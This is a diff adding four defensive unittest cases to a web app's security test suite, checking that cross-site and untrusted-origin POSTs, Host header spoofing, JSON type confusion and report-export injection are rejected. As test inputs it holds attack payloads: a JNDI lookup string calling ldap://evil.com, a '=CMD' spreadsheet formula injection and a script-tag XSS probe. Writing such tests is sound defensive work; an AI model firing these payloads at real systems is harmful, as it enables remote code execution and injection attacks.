@@ -402,6 +402,70 @@ class TestSecurityAndDefenseCapabilities(unittest.TestCase):
             limiter.record_violation("198.51.100.77")
         self.assertTrue(limiter.is_quarantined("198.51.100.77"))
 
+    def test_cross_site_csrf_and_untrusted_origin_blocked(self):
+        """Verify Sec-Fetch-Site: cross-site and untrusted Origin are blocked on POST /api/*."""
+        res_csrf = self.client.post(
+            "/api/analyze/code",
+            json={"source_code": "x = 1"},
+            headers={"Sec-Fetch-Site": "cross-site", "User-Agent": "NormalBrowser/1.0"},
+        )
+        self.assertEqual(res_csrf.status_code, 403)
+        self.assertEqual(res_csrf.json.get("shield_status"), "CROSS_SITE_REQUEST_BLOCKED")
+
+        res_origin = self.client.post(
+            "/api/analyze/code",
+            json={"source_code": "x = 1"},
+            headers={"Origin": "https://evil-attacker.example.com", "User-Agent": "NormalBrowser/1.0"},
+        )
+        self.assertEqual(res_origin.status_code, 403)
+        self.assertEqual(res_origin.json.get("shield_status"), "UNTRUSTED_ORIGIN_BLOCKED")
+
+    def test_host_header_poisoning_and_malicious_headers_blocked(self):
+        """Verify Host header spoofing and JNDI/CRLF payloads inside HTTP headers are blocked."""
+        res_host = self.client.get(
+            "/",
+            headers={"Host": "evil.com@target.com", "User-Agent": "NormalBrowser/1.0"},
+        )
+        self.assertEqual(res_host.status_code, 400)
+        self.assertEqual(res_host.json.get("shield_status"), "HOST_HEADER_POISONING_BLOCKED")
+
+        res_jndi = self.client.get(
+            "/",
+            headers={"Referer": "https://x.com/?q=${jndi:ldap://evil.com/a}", "User-Agent": "NormalBrowser/1.0"},
+        )
+        self.assertEqual(res_jndi.status_code, 403)
+        self.assertEqual(res_jndi.json.get("shield_status"), "MALICIOUS_HEADER_BLOCKED")
+
+    def test_strict_json_schema_and_type_confusion_rejected(self):
+        """Verify JSON type confusion and array root payloads return HTTP 400 instead of 500."""
+        res_arr = self.client.post("/api/analyze/code", data="[1, 2, 3]", content_type="application/json")
+        self.assertEqual(res_arr.status_code, 400)
+        self.assertEqual(res_arr.json.get("shield_status"), "INVALID_JSON_SCHEMA")
+
+        res_type = self.client.post("/api/analyze/code", json={"source_code": 12345})
+        self.assertEqual(res_type.status_code, 400)
+        self.assertEqual(res_type.json.get("shield_status"), "INVALID_JSON_SCHEMA")
+
+        res_hl = self.client.post("/api/export/sarif", json={"highlights": "not-a-list"})
+        self.assertEqual(res_hl.status_code, 400)
+        self.assertEqual(res_hl.json.get("shield_status"), "INVALID_JSON_SCHEMA")
+
+    def test_sanitized_404_and_markdown_formula_escaping(self):
+        """Verify 404 returns sanitized JSON and report exporter neutralizes formula injection."""
+        res_404 = self.client.get("/nonexistent-route-probe", headers={"User-Agent": "NormalBrowser/1.0"})
+        self.assertEqual(res_404.status_code, 404)
+        self.assertEqual(res_404.json["error"]["status"], "NOT_FOUND")
+
+        res_rep = self.client.post(
+            "/api/export/report",
+            json={"highlights": [{"rule_id": "=CMD|'/C calc'!A0", "category": "<script>alert(1)</script>"}]},
+            headers={"User-Agent": "NormalBrowser/1.0"},
+        )
+        self.assertEqual(res_rep.status_code, 200)
+        md = res_rep.json.get("report", "")
+        self.assertNotIn("<script>", md)
+        self.assertIn("'=CMD", md)
+
 
 if __name__ == "__main__":
     unittest.main()
